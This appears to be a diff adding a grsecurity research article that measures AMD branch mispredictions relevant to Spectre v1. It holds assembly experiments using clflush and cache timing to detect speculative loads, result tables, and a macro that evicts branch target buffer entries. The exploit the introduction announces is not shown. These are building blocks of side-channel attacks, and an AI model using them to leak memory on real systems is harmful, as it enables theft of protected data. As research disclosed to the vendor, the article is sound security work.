@@ -1,0 +1,1852 @@
+# The AMD Branch (Mis)predictor: Just Set it and Forget it!
+
+By Pawel Wieczorkiewicz
+
+February 22, 2022
+
+## Introduction
+
+In this blog article, we discuss some technical details of the AMD CPU branch predictor, focusing on its behavior with simple conditional branches. We also discuss how the behavior relates to exploitation of common and not so common Spectre v1 gadgets. As part of this discussion, we take a look at AMD's "*Software Techniques for Managing Speculation on AMD Processors*" white paper [[1]](https://developer.amd.com/wp-content/resources/Managing-Speculation-on-AMD-Processors.pdf) and evaluate the recommended mitigations (V1-1 to V1-3). Next, we implement a seemingly benign, artificial Spectre v1 gadget and exploit it as an easy-to-use arbitrary memory leak primitive. Finally, we reproduce the eBPF exploit described in the "*An Analysis of Speculative Type Confusion Vulnerabilities in the Wild*" paper [[2]](https://www.usenix.org/system/files/sec21-kirzner.pdf) to demonstrate the ease of exploiting such Spectre v1 gadgets on AMD CPUs (compared to Intel).
+
+This article is highly technical with plenty of empirical data presented in the form of diagrams, charts and listings. An intermediate level of understanding the microarchitectural details of modern CPUs is assumed. Whenever applicable, a brief introduction to the discussed topics is provided. *Too much for you? Not a problem, check our [final remarks](#final-remarks) section for a TL;DR.*
+
+To make this article somewhat easier to consume and digest, we aim to follow a FAQ-like document structure. The discussed topics are gradually presented with an increasing level of detail. Hopefully, this unusual blog post structure works well with the technical material described.
+
+Enjoy yet another story featuring mispredicted branches, Spectre v1 gadgets and a PoC or two.
+
+### Disclaimer
+
+Before this publication, we discussed our findings and observations with the AMD PSIRT team between January 7th and February 2nd 2022. AMD concluded they were all typical Spectre v1 scenarios and recommended applying mitigations as explained in their guide [[1]](https://developer.amd.com/wp-content/resources/Managing-Speculation-on-AMD-Processors.pdf). AMD (understandably and consistent with other chip-makers) did not want to comment on their branch predictor design, nor, in our opinion, seem interested in performing a more thorough analysis of the reported behavior and its effects. Whether such an analysis had been performed already before or was performed after our report, we do not know.
+
+Given this, we decided to investigate this issue thoroughly ourselves and present our research publicly here. We believe the suggested mitigations are impractical for the scenarios discussed in this article, for the reasons that the details below hopefully illuminate.
+
+## What's this about?
+
+The story began with a somewhat accidental, yet unexpected observation. At one point I asked myself: "Can a trivially computable, memory-access-free and likely latency-free conditional branch be mispredicted? If it can, what would be the circumstances?". The answers to the questions were somewhat already given. There are many reasons why modern CPUs can mispredict any branch. Microarchitectural resource contention, branch instruction misalignment, cache line or page boundary splitting could be some of the reasons. On top of that, there is also the technique of deliberate branch mistraining for Spectre v1 gadget exploitation.
+
+However, many vendors and security practitioners seem to share the common misconception that Spectre v1 gadgets are mainly about out-of-bound array memory accesses and consist of array bound checks with variable computation latency (typically a memory access). Here, I was thinking of trivially computable conditional branches, whose conditions operands are immediately available in general purpose registers. Is it possible to have such branches mispredicted in a controllable manner? Does it have an impact on security? Let's find out.
+
+I usually begin such research by implementing simple experiments using my favorite tool KTF (Kernel Test Framework [[3]](https://github.com/KernelTestFramework/ktf)), which I created a while ago with exactly such purposes in mind. KTF makes it easy to re-run the experiments in many different execution environments (bare-metal or virtualized) and comes with a few well-tested cache-based side-channel primitives.
+
+The first experiment I started with was as simple as this:
+
+#### Experiment 1
+
+``` x86asm
+0. mov $CACHE_LINE_ADDR, %rsi    ; memory address whose access latency allows to observe the mispredictions
+1. clflush (%rsi)                ; flush the cache line out of cache hierarchy to get a clean state
+2. sfence
+3. lfence                        ; make sure the cache line is really out
+
+4. xor %rdi, %rdi                ; set ZF=1
+5. jz END_LABEL                  ; if ZF==1 goto END_LABEL
+6. mov (%rsi), %rax              ; memory load to the flushed cache line; it never executes architecturally
+7. END_LABEL:
+
+8. measure CACHE_LINE_ADDR access time
+```
+
+The question was: how many times can the trivial always-taken branch at location 5 be mispredicted?
+
+I ran the code ten times in a loop of 100k iterations and counted all low-latency accesses to `CACHE_LINE_ADDR`, which were indicating a speculatively executed memory load. This is what I got:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor                
+Baseline: 200
+CL0,Iterations
+  6,100000
+  2,100000
+  4,100000
+  6,100000
+  5,100000
+  4,100000
+  4,100000
+  6,100000
+  4,100000
+  7,100000
+Total: 48
+```
+
+The column *CL0* (and *CL1* in later experiments) represents the number of times the measurement cache line has been speculatively loaded (i.e. the number of mispredictions) during *Iterations* number of the main loop iterations, for every of the ten executions. The *Total* is the sum of all the mispredictions that occurred. *Baseline* is the average number of CPU ticks it takes to access memory data from cache.
+
+I was not expecting this. A few irregular occurrences would not be shocking, but this was quite regular. The few years I spent in this field have taught me the hard way that this might not mean anything. There could be cache noise (e.g. due to frequent interrupts or sibling hyper-thread activity), a miscalculated baseline problem, fake signal due to floating vCPU of the VM I tested this on, or a gazillion of other reasons crippling the experiment.
+
+To quickly rule out some of these, I tend to add another non-colliding measurement cache line and measure both of the cache lines during the experiment runtime. If the signal does not change accordingly and reliably the experiment detected noise.
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the mispredictions
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the mispredictions
+2. clflush (%rsi)
+3. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+4. sfence
+5. lfence                        ; make sure the cache lines are really out
+
+6. xor %rdi, %rdi                ; set ZF=1
+7. jz END_LABEL                  ; if ZF==1 goto END_LABEL
+8. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+9. END_LABEL:
+
+A. measure CACHE_LINE_ADDR access time
+```
+
+I ran this code again in a loop of 100k iterations twice, each time using a different cache line at location 8. This is what I got for `%rsi`:
+
+| CACHE_LINE_0_ADDR                    | CACHE_LINE_1_ADDR                    |
+|--------------------------------------|--------------------------------------|
+| CPU: AMD EPYC 7601 32-Core Processor | CPU: AMD EPYC 7601 32-Core Processor |
+| Baseline: 200                        | Baseline: 200                        |
+| CL0,CL1,Iterations                   | CL0,CL1,Iterations                   |
+| 4, 0,100000                          | 0, 3,100000                          |
+| 2, 0,100000                          | 0, 3,100000                          |
+| 4, 0,100000                          | 0, 1,100000                          |
+| 1, 0,100000                          | 0, 3,100000                          |
+| 2, 0,100000                          | 0, 3,100000                          |
+| 3, 0,100000                          | 0, 2,100000                          |
+| 2, 0,100000                          | 0, 2,100000                          |
+| 4, 0,100000                          | 0, 2,100000                          |
+| 2, 0,100000                          | 0, 6,100000                          |
+| 4, 0,100000                          | 0, 3,100000                          |
+| Total: 28                            | Total: 28                            |
+
+At this point, I started to suspect that something might be really off, particularly since I also disabled interrupts for the loop (`cli`/`sti`) and made sure the system was idle.
+
+On the other hand, it is expected that a conditional branch like the above gets mispredicted at least once during main loop execution. In the hypothetical, ideal case of a very clean state of the Branch Prediction Unit (BPU), a newly encountered conditional branch usually falls under the static predictor outcome ruling. It then decides what to do based on a default heuristic (e.g. new forward branch always taken and backward branch always not-taken or vice versa). If you wonder why there is any prediction in the first place for branches like these, there will be an answer later on.
+
+Anyhow, one or maybe even two mispredictions per loop would be understandable, but several?
+
+I quickly re-tested the same code on different CPUs I had access to. Some of them were Intel, others AMD, some server and others client parts. I was expecting the usual: different results on different machines, without any clearly visible pattern forming. But this time the unusual happened.
+
+All AMD CPUs I tested it on displayed somewhat similar result patterns to the one presented above. Yet, all Intel CPUs displayed **no** mispredictions at all, regardless of the cache line I used.
+
+```
+CPU: Intel(R) Core(TM) i9-10980XE CPU @ 3.00GHz
+Frequency: 3000 MHz
+Baseline: 169
+CL0,CL1,Iterations
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+```
+
+It was getting interesting at this point. I double-checked that the memory access latency baseline was reasonable and that the cache oracle implementation still worked. I also made sure the code execution was pinned to a given logical CPU. I also re-ran the experiment with some deliberately incorrect baselines to see if I got noise, and I did.
+
+At this point, all signs pointed to there being something off with AMD CPUs and its mispredictions.
+
+Since we are dealing with a branch misprediction leading to the speculative execution of a memory load, we can put a serializing instruction right after the branch to stop the speculative execution. Thereby, we can have better confidence about the observation, since there should be no signal whatsoever.
+
+I ran the following code the same way as previous experiments:
+
+#### Experiment 2
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the mispredictions
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the mispredictions
+2. clflush (%rsi)
+3. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+4. sfence
+5. lfence                        ; make sure the cache lines are really out
+
+6. xor %rdi, %rdi                ; set ZF=1
+7. jz END_LABEL                  ; if ZF==1 goto END_LABEL
+8. lfence                        ; on AMD lfence can be set to dispatch serializing mode, which stops speculation
+9. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+A. END_LABEL:
+
+B. measure CACHE_LINE_ADDR access time
+```
+
+Lo and behold:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor                
+Baseline: 200
+CL0,CL1,Iterations
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+```
+
+No signal as anticipated. At this point, I convinced myself that I was seeing a frequent branch misprediction of this trivial conditional branch happening **only on AMD CPUs** and not on Intel CPUs.
+
+## Why is only AMD affected?
+
+To answer that, we need to learn a few things about the AMD branch predictor implementation. But before we do, let's run a few more experiments to get a better picture of the situation.
+
+What happens when I place the `lfence` right before the conditional branch?
+
+#### Experiment 3
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the mispredictions
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the mispredictions
+2. clflush (%rsi)
+3. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+4. sfence
+5. lfence                        ; make sure the cache lines are really out
+
+6. xor %rdi, %rdi                ; set ZF=1
+7. lfence                        ; on AMD lfence can be set to dispatch serializing mode, which stops speculation
+8. jz END_LABEL                  ; if ZF==1 goto END_LABEL
+9. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+A. END_LABEL:
+
+B. measure CACHE_LINE_ADDR access time
+```
+
+This is what I got:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor                
+Baseline: 200
+CL0,CL1,Iterations
+  6,  0,100000
+  5,  0,100000
+  7,  0,100000
+  8,  0,100000
+ 12,  0,100000
+  6,  0,100000
+  9,  0,100000
+ 10,  0,100000
+  8,  0,100000
+  9,  0,100000
+Total: 80
+  0,  6,100000
+  0,  7,100000
+  0,  8,100000
+  0,  9,100000
+  0,  5,100000
+  0,  7,100000
+  0,  8,100000
+  0,  8,100000
+  0,  8,100000
+  0,  9,100000
+Total: 75
+```
+
+It was a bit surprising to see a slight, but consistent increase of the misprediction rate as a result of placing the `lfence` before the jump. Is the serialization somehow related to issue at hand?
+
+The obvious next step was to try without any serialization at all:
+
+#### Experiment 4
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the mispredictions
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the mispredictions
+2. clflush (%rsi)
+3. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+4. sfence
+
+5. xor %rdi, %rdi                ; set ZF=1
+6. jz END_LABEL                  ; if ZF==1 goto END_LABEL
+7. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+8. END_LABEL:
+
+9. measure CACHE_LINE_ADDR access time
+```
+
+Result:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor                
+Baseline: 200
+CL0,CL1,Iterations
+  1,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  1,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  1,  0,100000
+Total: 3
+  0,  1,100000
+  0,  0,100000
+  0,  1,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  1,100000
+  0,  1,100000
+  0,  0,100000
+  0,  1,100000
+Total: 5
+```
+
+It looked like the signal was still there, but noticeably weaker. Let's then remove the `sfence` as well:
+
+#### Experiment 5
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the mis-predictions
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the mis-predictions
+2. clflush (%rsi)
+3. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+
+4. xor %rdi, %rdi                ; set ZF=1
+5. jz END_LABEL                  ; if ZF==1 goto END_LABEL
+6. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+7. END_LABEL:
+
+8. measure CACHE_LINE_ADDR access time
+```
+
+Result:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor                
+Baseline: 200
+CL0,CL1,Iterations
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+```
+
+No signal at all! I was not expecting that. After all, the `sfence` instruction should not be that relevant here; it is not serializing and it should not affect the branch misprediction at all. Quite the opposite, assuming the `sfence` was required to make sure the cache lines are flushed. Without it, the signal should be (falsely) stronger. So at least the results obtained with and without the `sfence` should indicate presence of the signal.
+
+I was curious if the difference was just the result of a delay caused by the mere presence of the `sfence`, or something else. So, I decided to try with another instruction that is neither serializing nor memory ordering. I decided to go with a `pause` instruction for this purpose.
+
+#### Experiment 6
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the mispredictions
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the mispredictions
+2. clflush (%rsi)
+3. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+4. pause
+
+5. xor %rdi, %rdi                ; set ZF=1
+6. jz END_LABEL                  ; if ZF==1 goto END_LABEL
+7. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+8. END_LABEL:
+
+9. measure CACHE_LINE_ADDR access time
+```
+
+Result:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor                
+Baseline: 200
+CL0,CL1,Iterations
+  2,  0,100000
+  1,  0,100000
+  0,  0,100000
+  1,  0,100000
+  2,  0,100000
+  0,  0,100000
+  1,  0,100000
+  0,  0,100000
+  0,  0,100000
+  2,  0,100000
+Total: 9
+  0,  1,100000
+  0,  2,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  1,100000
+  0,  0,100000
+Total: 4
+```
+
+The signal is back! Let's try with `mfence` now, which is serializing on AMD:
+
+#### Experiment 7
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the mispredictions
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the mispredictions
+2. clflush (%rsi)
+3. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+4. mfence
+
+5. xor %rdi, %rdi                ; set ZF=1
+6. jz END_LABEL                  ; if ZF==1 goto END_LABEL
+7. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+8. END_LABEL:
+
+9. measure CACHE_LINE_ADDR access time
+```
+
+Result:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor                
+Baseline: 200
+CL0,CL1,Iterations
+  3,  0,100000
+  2,  0,100000
+  0,  0,100000
+  1,  0,100000
+  0,  0,100000
+  0,  0,100000
+  3,  0,100000
+  1,  0,100000
+  1,  0,100000
+  0,  0,100000
+Total: 11
+  0,  0,100000
+  0,  2,100000
+  0,  2,100000
+  0,  1,100000
+  0,  0,100000
+  0,  3,100000
+  0,  1,100000
+  0,  2,100000
+  0,  1,100000
+  0,  2,100000
+Total: 14
+```
+
+As expected, a much stronger signal with the `mfence` instruction than the `pause` instruction.
+
+## Why is the serialization necessary?
+
+I was confused for a while, but a peek at the "*AMD64 Architecture Programmer’s Manual Volume 3: General-Purpose and System Instructions*" [[4]](https://www.amd.com/system/files/TechDocs/24594.pdf) section describing the `clflush` instruction helped me understand. It turned out that the problem was caused by the weakly ordered `clflush` instructions with respect to speculative memory loads. Let's quote the manual: "*[...] the CLFLUSH instruction is weakly ordered with respect to other instructions that operate on memory. Speculative loads initiated by the processor, or specified explicitly using cache-prefetch instructions, can be reordered around a CLFLUSH instruction. Such reordering can invalidate a speculatively prefetched cache line, unintentionally defeating the prefetch operation.*"
+
+Apparently, this is what was happening here. The speculative load got reordered with the `clflush` and executed before the flush. The `clflush` instruction was unintentionally masking the signal. The manual also says:
+
+"*The only way to avoid this situation is to use the MFENCE instruction after the CLFLUSH instruction to force strong-ordering of the CLFLUSH instruction with respect to subsequent memory operations.*"
+
+Here we go. From now on, we will be using the `mfence` instruction to order the `clflush` instructions' execution properly.
+
+## What about backward conditional branches?
+
+So far, I was experimenting with forward always-taken branches. But the BPU may treat backward conditional branches differently. Let's take a look at backward always-taken branches now.
+
+Similar to the previous experiments, I ran this one ten times in a loop of 100k iterations using the following backward conditional branch code construct:
+
+#### Experiment 8
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the mispredictions
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the mispredictions
+2. clflush (%rsi)
+3. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+4. mfence
+
+5. jmp BRANCH_LABEL              ; go to the backward branch
+6. RETURN_LABEL:                 ; this is the backward branch target 
+7. jmp END_LABEL                 ; go to the measurements
+
+8. ALIGN 64                      ; This alignment construct serves the purpose of isolating the backward 
+9. ud2                           ; branch from the earlier branches. This is important, because the density 
+A. ALIGN 64                      ; of branches per cache line matters.
+
+B. BRANCH_LABEL:
+C. xor %rdi, %rdi                ; set ZF=1
+D. jz RETURN_LABEL               ; if ZF==1 goto RETURN_LABEL
+E. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+F. END_LABEL:
+
+10. measure CACHE_LINE_ADDR access time
+```
+
+Result:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor                
+Baseline: 200
+CL0,CL1,Iterations
+  2,  0,100000
+  2,  0,100000
+  0,  0,100000
+  1,  0,100000
+  2,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  3,  0,100000
+  1,  0,100000
+Total: 14
+  0,  1,100000
+  0,  1,100000
+  0,  4,100000
+  0,  2,100000
+  0,  1,100000
+  0,  2,100000
+  0,  2,100000
+  0,  7,100000
+  0,  4,100000
+  0,  4,100000
+Total: 28
+```
+
+The signal with a fairly similar pattern is clearly there, hence there seems to be no difference compared to forward conditional branches.
+
+### What about Intel?
+
+Running the backward conditional branch experiment on an Intel CPU gave the following result:
+
+```
+CPU: Intel(R) Core(TM) i9-10980XE CPU @ 3.00GHz
+Frequency: 3000 MHz
+Baseline: 194
+CL0,CL1,Iterations
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+```
+
+Again, no signal whatsoever.
+
+I also ran all the previous experiments using the backward conditional branch code construct on all the machines I had access to. All results were similar to the forward conditional branch case results. Hence, the inevitable conclusion must be that **the direction of a conditional branch does not affect the misprediction rate** at all. This is a very relevant observation, which will help to understand the root cause of the mispredictions.
+
+## What CPUs you have tested this on?
+
+As seen in the below charts, we have performed experiments on:
+
+- AMD EPYC 7601 32-Core (Zen1 Server)
+- AMD EPYC 7742 64-Core (Zen2 Server)
+- AMD EPYC 7R13 48-Core (Zen3 Server)
+- AMD Ryzen Threadripper 1950X (Zen2 Client)
+- AMD Ryzen 5 5600G with Radeon Graphics (Zen3 Client)
+- Intel(R) Core(TM) i7-3770S (Ivy Bridge Client)
+- Intel(R) Core(TM) i9-10980XE (Cascade Lake Client)
+- Intel(R) Xeon(R) CPU E5-2670 0 (Sandy Bridge EP Server)
+- Intel(R) Xeon(R) CPU E5-2695 v4 (Broadwell Server)
+- Intel(R) Xeon(R) Gold 6258R (Cascade Lake Server)
+
+![](https://grsecurity.net/set_it_and_forget_it_imgs/forward_cond_branch_mispredict_rate.png)
+
+![](https://grsecurity.net/set_it_and_forget_it_imgs/backward_cond_branch_mispredict_rate.png)
+
+## How does the AMD branch predictor work?
+
+In order to understand the root cause of the trivial conditional branch mispredictions, it is crucial to learn a few things about the internals of AMD's branch predictor. The detailed design of the AMD branch predictor has not been publicly disclosed. This isn't unusual, as silicon vendors typically like to keep such intellectual property as trade secrets. However, there is plenty of interesting information available in various online sources. The best source for such information is the *AMD Software Optimization Guide* (available for different AMD processor families at [[5]](https://developer.amd.com/resources/developer-guides-manuals/)), but I also found a few other materials quite insightful and interesting: [[6]](https://en.wikichip.org/wiki/amd/microarchitectures/zen_2), [[7]](https://en.wikichip.org/wiki/amd/microarchitectures/zen), [[8]](https://en.wikichip.org/wiki/amd/microarchitectures/zen_3), [[9]](https://blog.cloudflare.com/branch-predictor/), [[10]](https://en.wikipedia.org/wiki/Branch_predictor), [[11]](http://www.ece.uah.edu/~milenka/docs/VladimirUzelac.thesis.pdf), [[12]](https://xania.org/201602/bpu-part-three).
+
+### What is the branch predictor for?
+
+The branch predictor (BPU - Branch Predictor Unit) exists in modern superscalar and out-of-order CPUs to maximize instruction throughput between the CPU's frontend (fetch and decode) and backend (execute). The modern superscalar, multi-way execution pipelines of the backend must be constantly saturated in order to avoid wasteful stalls and keep the utilization up. To make this possible, the process of identifying branches and predicting their targets must happen as early as possible. This happens in the frontend, where the blocks of instructions are fetched, decoded and sent over to the backend for execution.
+
+It's worth noting that there are a few different types of branches which complicate the branch prediction process:
+
+- direct
+  - unconditional branches (`JMP` or `CALL`),
+  - conditional branches (`Jcc`)
+    - taken
+    - not-taken
+- indirect
+  - unconditional branches (`JMP *REG`, `CALL *REG` and `RET`).
+
+For the sake of brevity, let's ignore x86's NEAR and FAR branch subcategories.
+
+The frontend has to keep up with supplying new instruction to the backend. Upon a branch, however, it is problematic for the frontend to select the location in memory for the next instruction to fetch. That's because the branch instructions are evaluated in the backend. The frontend must not wait for the backend and its BPU has to make a prediction for the following parameters of different branch types:
+
+- direct
+  - unconditional branches - what is the **target** of the branch (where's the next instruction)
+  - conditional branches - is the branch taken or not-taken
+    - taken - what is the **target** of the branch (where's the next instruction)
+    - not-taken - the target is the next instruction
+- indirect
+  - unconditional branches - what is the **target** of the branch (where's the next instruction)
+
+The direct unconditional branches are relatively simple, because they have a static target, usually encoded as part of the instruction itself and they are always taken. The indirect unconditional branches are more problematic, because while they are always taken, their target is not encoded as part of the instruction and may change during execution. The direct conditional branches are also problematic, because first they need to be evaluated for the condition (taken or not-taken) and then their target has to be identified. The direct conditional branch's target is part of the instruction itself and hence cannot change during execution, but the taken branch has a different target than the not-taken one. Furthermore, both properties (the condition and the target) are evaluated later by the backend. Hence, the BPU has to predict **both** the condition **and** the target.
+
+Thus, **all** branches must be predicted regardless of their type. If the BPU prediction is wrong (misprediction), the backend will eventually realize that after evaluating the branch and will flush the pipeline from the incorrectly executed instructions (uops). It will also trigger a re-steer of the frontend in order to resume the work with the correct instructions.
+
+It is worth noting that the same is true for other types of instructions, not only branches. In order to avoid stalling the execution pipelines, most latency operations are predicted. It allows resolving any blocking dependencies between uops and having them executed (this is called *speculative execution*). At some point, when the backend detects a misprediction, the pipeline is flushed and corrected computations are performed again, otherwise the backend retires the executed uops and moves on.
+
+### What are the components of AMD's BPU?
+
+The exact design in unknown and it also varies between different microarchitectures of AMD CPUs like Zen1, Zen2 and Zen3. However, the *AMD Software Optimization Guide* [[13]](https://developer.amd.com/wp-content/resources/56305.zip) specifies the following BPU components:
+
+- Next-Address Logic (NAL) - determines addresses for instruction block fetches. Without branches, the NAL calculates the address of the next sequential block. With branches, the branch predictor redirects the NAL to the non-sequential instruction block. Blocks are 64-bytes long (cache line size).
+
+- Branch Target Buffer (BTB) - it is a three-level structure on Zen1 and Zen2 and two-level structure on Zen3. It is indexed with an address of the current fetch block. It consists of entries storing information about executed branch instructions (e.g. the branch instruction logical address and its target address). According to the documentation, each entry can describe up to two branches per 64-byte aligned block, provided the first branch is a conditional branch (otherwise, more entries are used which increases prediction latency).
+
+- The zero level of BTB can hold:
+  - Zen1: 4 forward and 4 backward branches and predicts without a bubble
+  - Zen2: 8 forward and 8 backward branches and predicts without a bubble
+- The first level of BTB has:
+  - Zen1: 256 entries and predicts with a single bubble
+  - Zen2: 512 entries and predicts with a single bubble
+  - Zen3: 1024 entries and predicts without a bubble for conditional and unconditional branches (single cycle for calls, returns and indirect branches)
+- The second level of BTB has:
+  - Zen1: 4096 entries and predicts with four bubbles
+  - Zen2: 7168 entries and predicts with four bubbles
+  - Zen3: 6656 entries and predicts with three bubbles
+
+A bubble is a pipeline progressing stall (no actual work executed by the pipeline's stages).
+
+Interestingly, the *AMD Software Optimization Guide* for AMD Family 19h [[14]](https://www.amd.com/system/files/TechDocs/56665.zip) has the following information:
+
+"*Each BTB entry has limited target address storage shared between the two branches; Branch targets that differ from the fetch address in a large number of the least significant bits can limit a BTB entry to holding a single branch*"
+
+This information will be relevant later.
+
+- Return Address Stack (RAS) - implemented as a stack structure with 32 entries (per hyper-thread) storing return addresses of previously encountered `call` instructions. It is used to predict target addresses for `RET` instructions, before the program stack in memory can be consulted.
+- Indirect Target Predictor (ITA / ITP) - implemented as a 512 entry (Zen1), 1024 entry (Zen2) or 1536 entry (Zen3) array used to store and predict target addresses for indirect unconditional branches.
+- Advanced Conditional Branch Direction Predictor - predicts the direction of direct conditional branches. According to the documentation: ***"Only branches that have been previously discovered to have both taken and fall-through behavior will use the conditional predictor."***. The conditional branch predictor employs a Global History scheme to track predictions of previously executed branches and correlate future branch predictions with the former ones. ***"Global history is not updated for never-taken branches"***. The documentation also explicitly says: ***"Conditional branches that have not yet been discovered to be taken are not marked in the BTB. These branches are implicitly predicted not-taken. Conditional branches are predicted as always-taken after they are first discovered to be taken. Conditional branches that are in the always-taken state are subsequently changed to the dynamic state if they are subsequently discovered to be not-taken, at which point they are eligible for prediction with the dynamic conditional predictor."***
+- Fetch Window Tracking Structure
+
+## What do we know so far?
+
+We know that the trivial latency-free conditional branches are frequently mispredicted by AMD CPUs, but not by Intel CPUs. The direction of these branches (forward vs backward) does not matter. We also know that the branch used for the previous experiments is an always-taken branch.
+
+### Which BPU components could be at play here?
+
+Since the branch is an always-taken branch, its direction is irrelevant, and we know that with the AMD BPU: ***"Only branches that have been previously discovered to have both taken and fall-through behavior will use the conditional predictor."*** The Advanced Conditional Branch Direction Predictor likely plays no role. The RAS and ITA/ITP components are not used for direct conditional branches at all.
+
+This leaves us with the BTB as a likely suspect. Indeed, when we take a closer look at what the documentation says about it: ***"Conditional branches that have not yet been discovered to be taken are not marked in the BTB. These branches are implicitly predicted not-taken."***, we get a better idea of what is going on. I believe the root cause for these mispredictions can be explained by reversing the implication above:
+
+**If there is no entry in the BTB for a given conditional branch, the branch will be always predicted as not-taken.**
+
+That's it.
+
+The branch mispredictions we are observing are very likely caused by their corresponding BTB entry evictions.
+
+### What causes the BTB evictions?
+
+There could be many reasons. Essentially, any foreign code executed on the same logical CPU as our experiment can accidently evict the entry. The foreign code execution could be a result of an NMI (non-maskable interrupt), SMI (system management interrupt), PMI (performance monitoring interrupt), context switch of the process of vCPU, or any other similar reason.
+
+Since the BPU resources are shared on AMD CPUs, any code running on a sibling hyper-thread alongside our experiment can also trigger the BTB entry eviction. A bit more on this later.
+
+## Can we deliberately evict any BTB entry for any branch?
+
+We sure can! The simplest way to achieve that is to flush the entire BTB. To do so we just need to execute a large enough number of the consecutive direct unconditional branch instructions (e.g. `jmp` instructions), each of which will take at least one entry in the BTB. For more details see the [[9]](https://blog.cloudflare.com/branch-predictor/) and [[12]](https://xania.org/201602/bpu-part-three) blog posts.
+
+In my experiments, I used the following code for flushing the BTB entries:
+
+``` x86asm
+.macro flush_btb NUMBER
+    .align 64      ; start at a cache-line size aligned address
+    .rept \NUMBER  ; repeat the code between .rept and .endr directives a NUMBER of times
+        jmp 1f     ; first unconditional jump
+        .rept 30   ; half-cache-line-size padding
+            nop  
+        .endr    
+1:      jmp 2f     ; second unconditional jump
+        .rept 29   ; full cache-line-size padding
+            nop  
+        .endr    
+2:      nop      
+    .endr        
+.endm
+```
+
